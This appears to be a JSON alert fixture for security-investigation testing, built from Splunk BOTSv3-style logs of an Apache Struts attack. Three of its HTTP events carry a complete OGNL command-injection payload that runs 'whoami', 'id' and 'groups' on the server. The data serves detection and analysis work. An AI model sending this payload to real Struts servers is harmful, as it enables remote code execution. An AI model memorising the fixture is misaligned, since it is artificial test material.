@@ -1,0 +1,152 @@
+{
+  "alert_id": "botsv3-command_injection-tool_failure",
+  "family": "command_injection",
+  "host": "FYODOR-L",
+  "source_ip": "118.111.168.230",
+  "time_start": "2018-08-20T11:05:40.000Z",
+  "time_end": "2018-08-20T11:06:20.793Z",
+  "n_matched_events": 4,
+  "signature": "Attacker tool executing commands through vulnerable Struts endpoint",
+  "matched_events": [
+    {
+      "event_id": "470d369fc2f247f05b84ad56e65347d7c9a6324d1aea7aa080d29586fef91e60",
+      "timestamp": "2018-08-20T10:45:40.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "NT AUTHORITY\\SYSTEM",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": "C:\\Windows\\System32\\svchost.exe -k netsvcs -s Schedule",
+      "process": "C:\\Windows\\System32\\svchost.exe",
+      "parent_process": "C:\\Windows\\System32\\services.exe",
+      "signature": "Host Sysmon heartbeat (coverage shoulder)",
+      "attack_category": null,
+      "mitre_techniques": [],
+      "tactics": [],
+      "severity": "info",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon'/><EventID>1</EventID><TimeCreated SystemTime='2018-08-20T10:45:40.000'/><Computer>FYODOR-L.froth.ly</Computer></System><EventData><Data Name='UtcTime'>2018-08-20 10:45:40.000</Data><Data Name='Image'>C:\\Windows\\System32\\svchost.exe</Data><Data Name='CommandLine'>C:\\Windows\\System32\\svchost.exe -k netsvcs -s Schedule</Data><Data Name='ParentImage'>C:\\Windows\\System32\\services.exe</Data></EventData></Event>"
+    },
+    {
+      "event_id": "c67a6f674f8104bd840cd57d4cf5a093f7f39d7662295d628b8bcc2b21010204",
+      "timestamp": "2018-08-20T11:05:43.345Z",
+      "index": "botsv3",
+      "source": "stream:http",
+      "sourcetype": "stream:http",
+      "host": "hoth",
+      "source_ip": "192.168.8.103",
+      "destination_ip": "192.168.9.30",
+      "source_port": 65238,
+      "destination_port": 8080,
+      "username": null,
+      "http_method": "POST",
+      "url": "192.168.9.30:8080/frothlyinventory/integration/saveGangster.action",
+      "uri_path": "/frothlyinventory/integration/saveGangster.action",
+      "status_code": 200,
+      "command": "whoami",
+      "process": null,
+      "parent_process": null,
+      "signature": "Apache Struts OGNL command injection",
+      "attack_category": "command_injection",
+      "mitre_techniques": [
+        "T1190",
+        "T1059.004"
+      ],
+      "tactics": [
+        "initial-access",
+        "execution"
+      ],
+      "severity": "critical",
+      "event_message": "{\"endtime\":\"2018-08-20T11:05:43.345857Z\",\"timestamp\":\"2018-08-20T11:05:40.694678Z\",\"bytes\":1579,\"src_mac\":\"00:21:A0:AA:0B:BC\",\"src_port\":65238,\"bytes_in\":1469,\"dest_ip\":\"192.168.9.30\",\"dest_mac\":\"00:0C:29:FB:12:05\",\"dest_port\":8080,\"bytes_out\":110,\"time_taken\":2731518,\"transport\":\"tcp\",\"flow_id\":\"39b35f33-6559-4637-b706-3e2bf68b9fa7\",\"src_ip\":\"192.168.8.103\",\"http_comment\":\"HTTP/1.1 200 OK\",\"http_content_length\":8,\"form_data\":\"age=1&__checkbox_bustedBefore=true&name=${(#szgx='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='whoami').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.close())}&description=1\",\"site\":\"192.168.9.30:8080\",\"http_method\":\"POST\",\"server\":\"Apache-Coyote/1.1\",\"status\":200,\"uri_path\":\"/frothlyinventory/integration/saveGangster.action\",\"http_user_agent\":\"python-requests/2.18.4\",\"pro…[truncated]"
+    },
+    {
+      "event_id": "12eaa790ea2236d6bae08fe395d45555cc1f415dee986bafed068d198529ad75",
+      "timestamp": "2018-08-20T11:06:02.280Z",
+      "index": "botsv3",
+      "source": "stream:http",
+      "sourcetype": "stream:http",
+      "host": "hoth",
+      "source_ip": "192.168.8.103",
+      "destination_ip": "192.168.9.30",
+      "source_port": 65257,
+      "destination_port": 8080,
+      "username": null,
+      "http_method": "POST",
+      "url": "192.168.9.30:8080/frothlyinventory/integration/saveGangster.action",
+      "uri_path": "/frothlyinventory/integration/saveGangster.action",
+      "status_code": 200,
+      "command": "id",
+      "process": null,
+      "parent_process": null,
+      "signature": "Apache Struts OGNL command injection",
+      "attack_category": "command_injection",
+      "mitre_techniques": [
+        "T1190",
+        "T1059.004"
+      ],
+      "tactics": [
+        "initial-access",
+        "execution"
+      ],
+      "severity": "critical",
+      "event_message": "{\"endtime\":\"2018-08-20T11:06:02.281817Z\",\"timestamp\":\"2018-08-20T11:06:02.139610Z\",\"bytes\":1622,\"src_mac\":\"00:21:A0:AA:0B:BC\",\"src_port\":65257,\"bytes_in\":1465,\"dest_ip\":\"192.168.9.30\",\"dest_mac\":\"00:0C:29:FB:12:05\",\"dest_port\":8080,\"bytes_out\":157,\"time_taken\":232445,\"transport\":\"tcp\",\"flow_id\":\"9177fe35-fc3f-435e-b27b-4a57d6e1ba5c\",\"src_ip\":\"192.168.8.103\",\"http_comment\":\"HTTP/1.1 200 OK\",\"http_content_length\":54,\"form_data\":\"age=1&__checkbox_bustedBefore=true&name=${(#szgx='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='id').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.close())}&description=1\",\"site\":\"192.168.9.30:8080\",\"http_method\":\"POST\",\"server\":\"Apache-Coyote/1.1\",\"status\":200,\"uri_path\":\"/frothlyinventory/integration/saveGangster.action\",\"http_user_agent\":\"python-requests/2.18.4\",\"protoco…[truncated]"
+    },
+    {
+      "event_id": "926fb1226fb71c6b45da6772a127ea6ca921c1764f580c2a76d708b392fbf011",
+      "timestamp": "2018-08-20T11:06:20.793Z",
+      "index": "botsv3",
+      "source": "stream:http",
+      "sourcetype": "stream:http",
+      "host": "hoth",
+      "source_ip": "192.168.8.103",
+      "destination_ip": "192.168.9.30",
+      "source_port": 65278,
+      "destination_port": 8080,
+      "username": null,
+      "http_method": "POST",
+      "url": "192.168.9.30:8080/frothlyinventory/integration/saveGangster.action",
+      "uri_path": "/frothlyinventory/integration/saveGangster.action",
+      "status_code": 200,
+      "command": "groups",
+      "process": null,
+      "parent_process": null,
+      "signature": "Apache Struts OGNL command injection",
+      "attack_category": "command_injection",
+      "mitre_techniques": [
+        "T1190",
+        "T1059.004"
+      ],
+      "tactics": [
+        "initial-access",
+        "execution"
+      ],
+      "severity": "critical",
+      "event_message": "{\"endtime\":\"2018-08-20T11:06:20.794579Z\",\"timestamp\":\"2018-08-20T11:06:20.744761Z\",\"bytes\":1579,\"src_mac\":\"00:21:A0:AA:0B:BC\",\"src_port\":65278,\"bytes_in\":1469,\"dest_ip\":\"192.168.9.30\",\"dest_mac\":\"00:0C:29:FB:12:05\",\"dest_port\":8080,\"bytes_out\":110,\"time_taken\":132515,\"transport\":\"tcp\",\"flow_id\":\"aaf80bc6-8ce6-41d4-8638-73fff13d4e4b\",\"src_ip\":\"192.168.8.103\",\"http_comment\":\"HTTP/1.1 200 OK\",\"http_content_length\":8,\"form_data\":\"age=1&__checkbox_bustedBefore=true&name=${(#szgx='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='groups').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.close())}&description=1\",\"site\":\"192.168.9.30:8080\",\"http_method\":\"POST\",\"server\":\"Apache-Coyote/1.1\",\"status\":200,\"uri_path\":\"/frothlyinventory/integration/saveGangster.action\",\"http_user_agent\":\"python-requests/2.18.4\",\"prot…[truncated]"
+    }
+  ],
+  "investigation_scope": {
+    "time_start": "2018-08-20T11:05:40.000Z",
+    "time_end": "2018-08-20T11:06:20.793Z",
+    "hosts": [
+      "FYODOR-L",
+      "hoth"
+    ],
+    "source_ips": [
+      "192.168.8.103"
+    ],
+    "sourcetypes": [
+      "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "stream:http"
+    ],
+    "n_events": 4,
+    "window_rule": "analysis_window = alert.time_start .. +window_minutes (30); shoulders = +/- shoulder_minutes",
+    "coverage_means": "Variant fixture author-controlled; not a Splunk ingestion certificate."
+  }
+}
